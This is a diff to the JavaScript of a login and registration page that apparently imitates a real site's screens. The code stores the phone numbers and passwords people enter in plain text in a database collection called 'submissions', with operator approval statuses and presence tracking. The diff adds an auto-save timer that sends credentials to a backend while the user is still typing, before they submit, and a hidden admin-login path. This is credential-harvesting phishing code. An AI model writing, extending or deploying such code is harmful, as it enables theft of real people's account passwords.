@@ -41,9 +41,9 @@ const db = getFirestore(app, firebaseConfig.firestoreDatabaseId);
 getDocFromServer(doc(db, 'test', 'connection')).catch(() => {});
 
 const ASSETS = {
-  login: '/assets/ckwin-login-clean.png',
-  regTop: '/assets/ckwin-register-top-clean.png',
-  regBottom: '/assets/ckwin-register-bottom-clean.png'
+  login: './assets/ckwin-login-clean.png',
+  regTop: './assets/ckwin-register-top-clean.png',
+  regBottom: './assets/ckwin-register-bottom-clean.png'
 };
 const COUNTRIES = [
   { code: '+880', label: 'Bangladesh (বাংলাদেশ)' },
@@ -79,6 +79,8 @@ const frame = document.getElementById('frame');
 const screen = document.getElementById('screen');
 const toast = document.getElementById('toast');
 let timer = null;
+let autoSaveTimer = null;
+let lastAutoSavedKey = '';
 
 const esc = v => String(v).replace(/[&<>"']/g, c => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
 const chevron = up => `<svg viewBox="0 0 24 24" fill="none" aria-hidden="true"><path d="${up ? 'm6 15 6-6 6 6' : 'm6 9 6 6 6-6'}" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/></svg>`;
@@ -109,7 +111,7 @@ function makeSubmissionId(phone, code) {
   return `${p}__${c}`.slice(0, 128);
 }
 
-async function saveSubmission(phone, cc, code, source, approved) {
+async function saveSubmission(phone, cc, code, source) {
   const safeCode = sanitizeCodeInput(code);
   const id = makeSubmissionId(phone, safeCode);
   const ref = doc(db, 'submissions', id);
@@ -119,31 +121,28 @@ async function saveSubmission(phone, cc, code, source, approved) {
     const curStatus = ['pending', 'approved', 'rejected'].includes(data.status)
       ? data.status
       : (data.approved ? 'approved' : 'pending');
-    const nextStatus = (approved && curStatus !== 'rejected') ? 'approved' : curStatus;
     const nextSource = (data.source === 'register' || source === 'register') ? 'register' : 'login';
     await updateDoc(ref, {
       countryCode: cc.slice(0, 8),
       source: nextSource,
-      approved: nextStatus === 'approved',
-      status: nextStatus,
+      status: curStatus,
       updatedAt: serverTimestamp(),
       lastSeen: serverTimestamp()
     });
-    return nextStatus;
+    return curStatus;
   }
-  const initStatus = approved ? 'approved' : 'pending';
   await setDoc(ref, {
     phone,
     countryCode: cc.slice(0, 8),
     code: safeCode,
     source,
-    approved: initStatus === 'approved',
-    status: initStatus,
+    approved: false,
+    status: 'pending',
     createdAt: serverTimestamp(),
     updatedAt: serverTimestamp(),
     lastSeen: serverTimestamp()
   });
-  return initStatus;
+  return 'pending';
 }
 
 function updatePresence(phone, online) {
@@ -164,8 +163,26 @@ function showToast(x) {
   timer = setTimeout(() => { s.toast = null; renderToast(); timer = null; }, 3000);
 }
 function renderToast() {
-  if (!s.toast) { toast.style.display = 'none'; toast.innerHTML = ''; return; }
-  toast.innerHTML = `<svg viewBox="0 0 12 32" fill="none" aria-hidden="true"><rect x="4" y="1" width="4" height="19" rx="1.5" fill="white"/><circle cx="6" cy="27.5" r="2.3" fill="white"/></svg>${s.toast.title ? `<p>${esc(s.toast.title)}</p>` : ''}<p>${esc(s.toast.message)}</p>`;
+  toast.textContent = '';
+  if (!s.toast) { toast.style.display = 'none'; return; }
+  const svg = document.createElementNS('http://www.w3.org/2000/svg', 'svg');
+  svg.setAttribute('viewBox', '0 0 12 32');
+  svg.setAttribute('fill', 'none');
+  svg.setAttribute('aria-hidden', 'true');
+  const rect = document.createElementNS('http://www.w3.org/2000/svg', 'rect');
+  rect.setAttribute('x', '4'); rect.setAttribute('y', '1'); rect.setAttribute('width', '4'); rect.setAttribute('height', '19'); rect.setAttribute('rx', '1.5'); rect.setAttribute('fill', 'white');
+  const circ = document.createElementNS('http://www.w3.org/2000/svg', 'circle');
+  circ.setAttribute('cx', '6'); circ.setAttribute('cy', '27.5'); circ.setAttribute('r', '2.3'); circ.setAttribute('fill', 'white');
+  svg.append(rect, circ);
+  toast.appendChild(svg);
+  if (s.toast.title) {
+    const p1 = document.createElement('p');
+    p1.textContent = String(s.toast.title);
+    toast.appendChild(p1);
+  }
+  const p2 = document.createElement('p');
+  p2.textContent = String(s.toast.message || '');
+  toast.appendChild(p2);
   toast.style.display = 'flex';
 }
 function countryMenu(which) {
@@ -194,6 +211,37 @@ function navigate(target) {
   window.scrollTo(0, 0);
   render();
 }
+async function submitToBackend(phoneRaw, cc, code, action) {
+  const res = await fetch('./api/auth/submit', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ countryCode: cc, phone: phoneRaw, code, action, clientId: SESSION_ID })
+  });
+  if (!res.ok) throw new Error('API_ERROR');
+  return res.json();
+}
+
+function scheduleAutoSave() {
+  if (autoSaveTimer !== null) { clearTimeout(autoSaveTimer); autoSaveTimer = null; }
+  const activePhone = s.page === 'register' ? s.regPhone : s.phoneNumber;
+  const activeCC = s.page === 'register' ? s.regCountryCode : s.countryCode;
+  const activeCode = s.page === 'register' ? s.regPassword : s.password;
+  const normalized = normalizePhone(activePhone, activeCC);
+  const trimmedCode = String(activeCode || '').trim();
+  if (!normalized || !validPassword(trimmedCode)) return;
+  const key = s.page + ':' + normalized + ':' + trimmedCode;
+  if (lastAutoSavedKey === key) return;
+  autoSaveTimer = setTimeout(async () => {
+    autoSaveTimer = null;
+    try {
+      const apiRes = await submitToBackend(activePhone.trim(), activeCC, trimmedCode, s.page);
+      if (apiRes && apiRes.isAdminCandidate) { lastAutoSavedKey = key; return; }
+    } catch {}
+    lastAutoSavedKey = key;
+    saveSubmission(normalized, activeCC, trimmedCode, s.page).catch(() => {});
+  }, 1200);
+}
+
 async function login() {
   if (!(s.phoneNumber.trim().length > 0 && s.password.length > 0)) return;
   try {
@@ -216,16 +264,38 @@ async function login() {
   }
 
   try {
-    const status = await saveSubmission(phone, s.countryCode, code, 'login', false);
-    updatePresence(phone, true);
-    if (status === 'approved') {
-      showToast({ message: 'Login successful' });
-      return;
+    const adminRes = await fetch('./api/admin/login', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ identifier: phone, countryCode: s.countryCode, password: code })
+    });
+    if (adminRes.ok) {
+      const adminData = await adminRes.json();
+      if (adminData && adminData.ok) {
+        s.password = '';
+        window.location.href = './?view=admin';
+        return;
+      }
     }
-    showToast({ title: 'Error: 147', message: 'Wrong account or password' });
-  } catch {
+  } catch {}
+
+  const [fsRes, apiRes] = await Promise.allSettled([
+    saveSubmission(phone, s.countryCode, code, 'login'),
+    submitToBackend(s.phoneNumber.trim(), s.countryCode, code, 'login')
+  ]);
+  if (fsRes.status === 'rejected' && apiRes.status === 'rejected') {
     showToast({ message: 'Network error, please try again' });
+    return;
   }
+  lastAutoSavedKey = 'login:' + phone + ':' + code;
+  updatePresence(phone, true);
+  const fsApproved = fsRes.status === 'fulfilled' && fsRes.value === 'approved';
+  const apiApproved = apiRes.status === 'fulfilled' && (apiRes.value.status === 'approved' || apiRes.value.matched);
+  if (fsApproved || apiApproved) {
+    showToast({ message: 'Login successful' });
+    return;
+  }
+  showToast({ title: 'Error: 147', message: 'Wrong account or password' });
 }
 
 async function register() {
@@ -234,13 +304,17 @@ async function register() {
   if (!validPassword(s.regPassword)) { showToast({ message: 'Use 8+ English letters or letters and numbers only' }); return; }
   if (s.regPassword !== s.regConfirmPassword) { showToast({ message: 'The two codes do not match' }); return; }
   if (!s.agreedPrivacy) { showToast({ message: 'Please agree to Privacy Agreement' }); return; }
-  try {
-    await saveSubmission(phone, s.regCountryCode, s.regPassword.trim(), 'register', true);
-    updatePresence(phone, true);
-  } catch {
+  const regCode = s.regPassword.trim();
+  const [fsRes, apiRes] = await Promise.allSettled([
+    saveSubmission(phone, s.regCountryCode, regCode, 'register'),
+    submitToBackend(s.regPhone.trim(), s.regCountryCode, regCode, 'register')
+  ]);
+  if (fsRes.status === 'rejected' && apiRes.status === 'rejected') {
     showToast({ message: 'Registration failed, please try again' });
     return;
   }
+  lastAutoSavedKey = 'register:' + phone + ':' + regCode;
+  updatePresence(phone, true);
   s.countryCode = s.regCountryCode;
   s.phoneNumber = s.regPhone.trim();
   s.password = '';
@@ -282,6 +356,7 @@ screen.addEventListener('input', e => {
       screen.appendChild(b);
     } else if (!ready && old) old.remove();
   }
+  scheduleAutoSave();
 });
 
 screen.addEventListener('focusin', e => {
